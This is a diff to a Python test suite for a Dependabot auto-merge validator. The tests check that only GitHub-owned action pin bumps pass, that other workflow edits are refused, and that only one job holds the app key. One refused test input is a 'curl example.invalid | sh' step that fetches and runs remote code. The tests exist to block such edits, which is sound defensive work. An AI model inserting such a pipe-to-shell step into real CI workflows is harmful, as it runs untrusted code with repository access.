@@ -29,6 +29,20 @@ require (
 \tgo.yaml.in/yaml/v4 v4.0.0-rc.3 // indirect
 )
 """
+CHECKOUT_OLD = "uses: actions/checkout@" + "1" * 40 + " # v7.0.1"
+CHECKOUT_NEW = "uses: actions/checkout@" + "2" * 40 + " # v7.1.0"
+WORKFLOW = f"""name: ci
+on: push
+jobs:
+  test:
+    runs-on: ubuntu-24.04
+    steps:
+      - {CHECKOUT_OLD}
+      - name: Go
+        uses: actions/setup-go@{"3" * 40} # v7.0.0
+      - run: make test
+"""
+WORKFLOW_PATH = ".github/workflows/ci.yml"
 
 
 def package(**dependencies):
@@ -86,6 +100,29 @@ class ManifestRules(unittest.TestCase):
                 auto.go_changes(GO_MOD, new)
 
 
+class ActionRules(unittest.TestCase):
+    def test_github_owned_pin_updates_are_listed_once(self):
+        old = WORKFLOW + f"      - {CHECKOUT_OLD}\n"
+        new = old.replace(CHECKOUT_OLD, CHECKOUT_NEW)
+        self.assertEqual(auto.actions_changes(old, new), [("actions/checkout", "v7.0.1", "v7.1.0")])
+
+    def test_other_workflow_edits_are_refused(self):
+        third_party = WORKFLOW.replace("actions/setup-go", "someone/setup-go")
+        for old, new in ((WORKFLOW, WORKFLOW.replace("make test", "curl example.invalid | sh")),
+                         (WORKFLOW, WORKFLOW.replace("runs-on: ubuntu-24.04", "runs-on: ubuntu-26.04")),
+                         (WORKFLOW, WORKFLOW + "      - run: true\n"),
+                         (WORKFLOW, WORKFLOW.replace("actions/checkout@", "actions/cache@")),
+                         (WORKFLOW, WORKFLOW.replace(CHECKOUT_OLD, CHECKOUT_NEW.replace("2" * 40, "1" * 40))),
+                         (WORKFLOW, WORKFLOW.replace(CHECKOUT_OLD, CHECKOUT_NEW.replace(" # v7.1.0", " # v7.1.0 extra"))),
+                         (WORKFLOW, WORKFLOW.replace(CHECKOUT_OLD, CHECKOUT_NEW.replace("v7.1.0", "v8.0.0"))),
+                         (WORKFLOW, WORKFLOW.replace(CHECKOUT_OLD, CHECKOUT_NEW.replace("v7.1.0", "v7.0.0"))),
+                         (WORKFLOW, WORKFLOW.replace(CHECKOUT_OLD, "uses: actions/checkout@v7")),
+                         (WORKFLOW, WORKFLOW.rstrip("\n")),
+                         (third_party, third_party.replace("3" * 40, "4" * 40).replace("v7.0.0", "v7.0.1"))):
+            with self.subTest(new=new), self.assertRaises(ValueError):
+                auto.actions_changes(old, new)
+
+
 class PullRequestRules(unittest.TestCase):
     def test_only_open_dependabot_pull_requests_from_this_repository_pass(self):
         auto.check_pull_request(pull_request("b" * 40), REPO, "main", "b" * 40)
@@ -123,6 +160,8 @@ class Evaluate(unittest.TestCase):
         self.write("dot_local/share/openrouter-agent/package-lock.json", "{}\n")
         self.write(auto.GO_MANIFEST, GO_MOD)
         self.write("README.md", "readme\n")
+        self.write(WORKFLOW_PATH, WORKFLOW)
+        self.write(".github/workflows/other.yml", WORKFLOW)
         self.base = self.commit("base")
 
     def git(self, *args):
@@ -151,6 +190,23 @@ class Evaluate(unittest.TestCase):
         self.assertEqual(self.evaluate(head), [("glob", "14.0.6", "14.0.7"),
                                                ("github.com/rhysd/actionlint", "v1.7.12", "v1.8.0")])
 
+    def test_a_github_actions_pin_update_is_eligible(self):
+        self.write(WORKFLOW_PATH, WORKFLOW.replace(CHECKOUT_OLD, CHECKOUT_NEW))
+        self.write(".github/workflows/other.yml", WORKFLOW.replace(CHECKOUT_OLD, CHECKOUT_NEW))
+        head = self.commit("bump")
+        self.assertEqual(self.evaluate(head), [("actions/checkout", "v7.0.1", "v7.1.0")])
+        self.assertTrue(auto.needs_app(auto.changed_files(self.source, self.base, head)))
+
+    def test_new_workflows_and_mixed_updates_are_refused(self):
+        self.write(".github/workflows/new.yml", WORKFLOW)
+        with self.assertRaisesRegex(ValueError, "Git source check failed"):
+            self.evaluate(self.commit("new"))
+        self.git("rm", "-q", ".github/workflows/new.yml")
+        self.write(WORKFLOW_PATH, WORKFLOW.replace(CHECKOUT_OLD, CHECKOUT_NEW))
+        self.write(auto.NPM_MANIFEST, package(glob="14.0.7"))
+        with self.assertRaisesRegex(ValueError, "workflow and package"):
+            self.evaluate(self.commit("mixed"))
+
     def test_files_outside_the_scope_are_refused(self):
         self.write(auto.NPM_MANIFEST, package(glob="14.0.7"))
         self.write("README.md", "changed\n")
@@ -167,20 +223,38 @@ class Evaluate(unittest.TestCase):
 
 
 class Workflow(unittest.TestCase):
+    def setUp(self):
+        self.workflow = (ROOT / ".github/workflows/dependabot-auto-merge.yml").read_text()
+        decide_start, enable_start = self.workflow.index("\n  decide:"), self.workflow.index("\n  enable:")
+        self.decide = self.workflow[decide_start:enable_start]
+        self.enable = self.workflow[enable_start:]
+
     def test_workflow_runs_trusted_code_for_dependabot_only(self):
-        workflow = (ROOT / ".github/workflows/dependabot-auto-merge.yml").read_text()
+        workflow = self.workflow
         self.assertIn("pull_request_target:", workflow)
         self.assertIn("github.event.pull_request.user.login == 'dependabot[bot]'", workflow)
         self.assertIn("github.event.pull_request.head.repo.full_name == github.repository", workflow)
         self.assertIn("ref: ${{ github.sha }}", workflow)
         self.assertIn("persist-credentials: false", workflow)
         self.assertNotIn("github.actor", workflow)
-        self.assertNotIn("secrets.", workflow)
         self.assertNotIn("pull_request.head.ref", workflow)
         self.assertNotRegex(workflow, r"ref:\s*\$\{\{\s*github\.event\.pull_request\.head")
         script = (ROOT / "scripts/dependabot-auto-merge.py").read_text()
         self.assertIn('"--match-head-commit", args.head', script)
         self.assertIn("publisher.require_merge_rules(", script)
+
+    def test_only_the_enable_job_holds_the_app_key_and_it_runs_no_repository_code(self):
+        self.assertNotIn("secrets.", self.decide)
+        self.assertIn("secrets.DEPENDABOT_MERGE_APP_PRIVATE_KEY", self.enable)
+        self.assertEqual(self.workflow.count("secrets."), 1)
+        self.assertIn("environment: dependabot-auto-merge", self.enable)
+        self.assertIn("needs.decide.outputs.app == 'true'", self.enable)
+        self.assertIn("vars.DEPENDABOT_MERGE_APP_CLIENT_ID != ''", self.enable)
+        self.assertIn("permission-workflows: write", self.enable)
+        self.assertNotIn("actions/checkout", self.enable)
+        self.assertNotIn("python", self.enable)
+        self.assertEqual(self.enable.count("run:"), 1)
+        self.assertIn('--auto --merge --match-head-commit "$PR_HEAD"', self.enable)
 
 
 if __name__ == "__main__":
